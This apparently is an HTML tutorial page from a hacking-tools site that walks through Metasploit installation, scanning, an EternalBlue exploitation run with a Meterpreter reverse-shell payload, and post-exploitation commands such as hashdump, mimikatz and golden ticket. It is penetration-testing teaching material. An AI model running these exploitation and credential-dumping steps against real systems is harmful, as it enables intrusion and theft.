@@ -1,0 +1,342 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Metasploit Framework - ZERO</title>
+    <link rel="stylesheet" href="../../css/style.css">
+    <link rel="stylesheet" href="../../css/emoji.css">
+    <link rel="stylesheet" href="../../css/comments.css">
+    <link rel="stylesheet" href="../../css/notifications.css">
+    <link rel="stylesheet" href="../../css/interactive.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="description" content="Complete guide to Metasploit Framework for penetration testing">
+</head>
+<body class="dark-mode">
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <span class="glitch" data-text="ZERO">ZERO</span>
+        </div>
+        <nav>
+            <ul class="main-nav">
+                <li><a href="../../index.html"><i class="fas fa-home"></i> Home</a></li>
+                <li><a href="../languages/index.html"><i class="fas fa-code"></i> Programming</a></li>
+                <li><a href="index.html" class="active"><i class="fas fa-tools"></i> Hacking Tools</a></li>
+                <li><a href="../security/index.html"><i class="fas fa-shield-alt"></i> Cybersecurity</a></li>
+                <li><a href="../ai/index.html"><i class="fas fa-brain"></i> AI & ML</a></li>
+                <li><a href="../tutorials/index.html"><i class="fas fa-book"></i> Tutorials</a></li>
+                <li><a href="../contact.html"><i class="fas fa-envelope"></i> Contact</a></li>
+            </ul>
+        </nav>
+    </header>
+
+    <!-- Main Content -->
+    <main class="tool-content">
+        <section class="hero">
+            <div class="hero-content">
+                <h1 class="glitch-title" data-text="METASPLOIT FRAMEWORK">METASPLOIT FRAMEWORK</h1>
+                <p>The world's most used penetration testing framework for developing and executing exploit code.</p>
+                <div class="cta-buttons">
+                    <a href="#installation" class="btn primary-btn glow-effect">Installation <i class="fas fa-download"></i></a>
+                    <a href="#usage" class="btn secondary-btn glow-effect">Usage Guide <i class="fas fa-book"></i></a>
+                </div>
+            </div>
+        </section>
+
+        <section id="installation" class="installation-guide">
+            <h2 class="section-title">INSTALLATION GUIDE</h2>
+            
+            <div class="installation-methods">
+                <div class="method-card">
+                    <h3><i class="fab fa-linux"></i> Linux Installation</h3>
+                    <div class="code-block">
+                        <pre><code># Ubuntu/Debian
+sudo apt update
+sudo apt install metasploit-framework
+
+# CentOS/RHEL
+sudo yum install metasploit-framework
+
+# Arch Linux
+sudo pacman -S metasploit
+
+# Manual installation
+curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall
+chmod +x msfinstall
+./msfinstall</code></pre>
+                    </div>
+                </div>
+
+                <div class="method-card">
+                    <h3><i class="fab fa-windows"></i> Windows Installation</h3>
+                    <div class="code-block">
+                        <pre><code># Download from official website
+https://www.metasploit.com/download
+
+# Or use Chocolatey
+choco install metasploit
+
+# Or use winget
+winget install Rapid7.Metasploit</code></pre>
+                    </div>
+                </div>
+
+                <div class="method-card">
+                    <h3><i class="fab fa-apple"></i> macOS Installation</h3>
+                    <div class="code-block">
+                        <pre><code># Using Homebrew
+brew install metasploit
+
+# Manual installation
+curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall
+chmod +x msfinstall
+./msfinstall</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="usage" class="usage-guide">
+            <h2 class="section-title">USAGE GUIDE</h2>
+            
+            <div class="usage-steps">
+                <div class="step-card">
+                    <h3>Step 1: Starting Metasploit</h3>
+                    <div class="code-block">
+                        <pre><code># Start Metasploit console
+msfconsole
+
+# Or with database
+msfconsole -q
+
+# Check database status
+msf6 > db_status</code></pre>
+                    </div>
+                </div>
+
+                <div class="step-card">
+                    <h3>Step 2: Information Gathering</h3>
+                    <div class="code-block">
+                        <pre><code># Search for modules
+msf6 > search type:auxiliary name:scanner
+
+# Use port scanner
+msf6 > use auxiliary/scanner/portscan/tcp
+msf6 auxiliary(scanner/portscan/tcp) > set RHOSTS 192.168.1.1
+msf6 auxiliary(scanner/portscan/tcp) > run
+
+# Use service detection
+msf6 > use auxiliary/scanner/ssh/ssh_version
+msf6 auxiliary(scanner/ssh/ssh_version) > set RHOSTS 192.168.1.1
+msf6 auxiliary(scanner/ssh/ssh_version) > run</code></pre>
+                    </div>
+                </div>
+
+                <div class="step-card">
+                    <h3>Step 3: Exploitation</h3>
+                    <div class="code-block">
+                        <pre><code># Search for exploits
+msf6 > search type:exploit platform:windows
+
+# Use an exploit
+msf6 > use exploit/windows/smb/ms17_010_eternalblue
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 192.168.1.100
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set PAYLOAD windows/x64/meterpreter/reverse_tcp
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set LHOST 192.168.1.10
+msf6 exploit(windows/smb/ms17_010_eternalblue) > exploit</code></pre>
+                    </div>
+                </div>
+
+                <div class="step-card">
+                    <h3>Step 4: Post Exploitation</h3>
+                    <div class="code-block">
+                        <pre><code># Once you have a session
+meterpreter > sysinfo
+meterpreter > getuid
+meterpreter > ps
+meterpreter > migrate [PID]
+meterpreter > hashdump
+meterpreter > download [file]
+meterpreter > upload [file] [path]
+meterpreter > shell</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="common-modules">
+            <h2 class="section-title">COMMON MODULES</h2>
+            
+            <div class="modules-grid">
+                <div class="module-card">
+                    <h3><i class="fas fa-search"></i> Auxiliary Modules</h3>
+                    <ul>
+                        <li><code>auxiliary/scanner/portscan/tcp</code> - TCP port scanner</li>
+                        <li><code>auxiliary/scanner/ssh/ssh_version</code> - SSH version detection</li>
+                        <li><code>auxiliary/scanner/http/http_version</code> - HTTP version detection</li>
+                        <li><code>auxiliary/scanner/smb/smb_version</code> - SMB version detection</li>
+                    </ul>
+                </div>
+
+                <div class="module-card">
+                    <h3><i class="fas fa-bug"></i> Exploit Modules</h3>
+                    <ul>
+                        <li><code>exploit/windows/smb/ms17_010_eternalblue</code> - EternalBlue exploit</li>
+                        <li><code>exploit/multi/handler</code> - Generic payload handler</li>
+                        <li><code>exploit/unix/webapp/php_include</code> - PHP include vulnerability</li>
+                        <li><code>exploit/linux/ssh/sshexec</code> - SSH command execution</li>
+                    </ul>
+                </div>
+
+                <div class="module-card">
+                    <h3><i class="fas fa-code"></i> Payload Modules</h3>
+                    <ul>
+                        <li><code>payload/windows/x64/meterpreter/reverse_tcp</code> - Windows reverse shell</li>
+                        <li><code>payload/linux/x86/shell_reverse_tcp</code> - Linux reverse shell</li>
+                        <li><code>payload/windows/x64/meterpreter/bind_tcp</code> - Windows bind shell</li>
+                        <li><code>payload/generic/shell_reverse_tcp</code> - Generic reverse shell</li>
+                    </ul>
+                </div>
+
+                <div class="module-card">
+                    <h3><i class="fas fa-tools"></i> Post Modules</h3>
+                    <ul>
+                        <li><code>post/windows/gather/enum_users</code> - Enumerate users</li>
+                        <li><code>post/windows/gather/enum_applications</code> - Enumerate applications</li>
+                        <li><code>post/windows/gather/enum_patches</code> - Enumerate patches</li>
+                        <li><code>post/windows/manage/migrate</code> - Process migration</li>
+                    </ul>
+                </div>
+            </div>
+        </section>
+
+        <section class="meterpreter-commands">
+            <h2 class="section-title">METERPRETER COMMANDS</h2>
+            
+            <div class="commands-grid">
+                <div class="command-category">
+                    <h3>System Information</h3>
+                    <div class="code-block">
+                        <pre><code>sysinfo          # System information
+getuid           # Current user
+getpid           # Current process ID
+ps               # List processes
+kill [PID]       # Kill process
+reboot           # Reboot system
+shutdown         # Shutdown system</code></pre>
+                    </div>
+                </div>
+
+                <div class="command-category">
+                    <h3>File Operations</h3>
+                    <div class="code-block">
+                        <pre><code>pwd              # Current directory
+ls               # List files
+cd [directory]   # Change directory
+download [file]  # Download file
+upload [file]    # Upload file
+edit [file]      # Edit file
+cat [file]       # View file
+rm [file]        # Delete file</code></pre>
+                    </div>
+                </div>
+
+                <div class="command-category">
+                    <h3>Network Operations</h3>
+                    <div class="code-block">
+                        <pre><code>ipconfig         # Network interfaces
+route            # Routing table
+portfwd          # Port forwarding
+socks4a          # SOCKS proxy
+ifconfig         # Network interfaces (Linux)</code></pre>
+                    </div>
+                </div>
+
+                <div class="command-category">
+                    <h3>Privilege Escalation</h3>
+                    <div class="code-block">
+                        <pre><code>getsystem        # Elevate privileges
+hashdump         # Dump password hashes
+load mimikatz    # Load Mimikatz
+kerberos         # Kerberos operations
+golden_ticket    # Golden ticket attack</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="best-practices">
+            <h2 class="section-title">BEST PRACTICES</h2>
+            
+            <div class="practices-list">
+                <div class="practice-item">
+                    <h3><i class="fas fa-shield-alt"></i> Legal and Ethical Use</h3>
+                    <p>Always obtain proper authorization before testing any system. Only use Metasploit on systems you own or have explicit permission to test.</p>
+                </div>
+
+                <div class="practice-item">
+                    <h3><i class="fas fa-database"></i> Database Management</h3>
+                    <p>Use the built-in database to track your findings and maintain organized records of your penetration testing activities.</p>
+                </div>
+
+                <div class="practice-item">
+                    <h3><i class="fas fa-sync"></i> Regular Updates</h3>
+                    <p>Keep Metasploit Framework updated to access the latest exploits, modules, and security patches.</p>
+                </div>
+
+                <div class="practice-item">
+                    <h3><i class="fas fa-documentation"></i> Documentation</h3>
+                    <p>Document all your testing activities, findings, and remediation recommendations for comprehensive reporting.</p>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">
+                <span class="glitch" data-text="ZERO">ZERO</span>
+                <p>The ultimate resource for hackers and programmers</p>
+            </div>
+            <div class="footer-links">
+                <div class="footer-column">
+                    <h3>Navigation</h3>
+                    <ul>
+                        <li><a href="../../index.html">Home</a></li>
+                        <li><a href="../languages/index.html">Programming</a></li>
+                        <li><a href="index.html">Hacking Tools</a></li>
+                        <li><a href="../security/index.html">Cybersecurity</a></li>
+                        <li><a href="../ai/index.html">AI & ML</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Resources</h3>
+                    <ul>
+                        <li><a href="../tutorials/index.html">Tutorials</a></li>
+                        <li><a href="../articles/index.html">Articles</a></li>
+                        <li><a href="../downloads/index.html">Downloads</a></li>
+                        <li><a href="../forum/index.html">Community Forum</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact</h3>
+                    <ul>
+                        <li><a href="https://t.me/ZERO_Contact" target="_blank"><i class="fab fa-telegram"></i> Telegram</a></li>
+                        <li><a href="../contact.html"><i class="fas fa-envelope"></i> Contact Form</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>&copy; 2025 ZERO. All Rights Reserved. The content on this website is for educational purposes only.</p>
+        </div>
+    </footer>
+
+    <script src="../../js/script.js"></script>
+    <script src="../../js/emoji.js"></script>
+    <script src="../../js/comments.js"></script>
+    <script src="../../js/terminal.js"></script>
+</body>
+</html> 
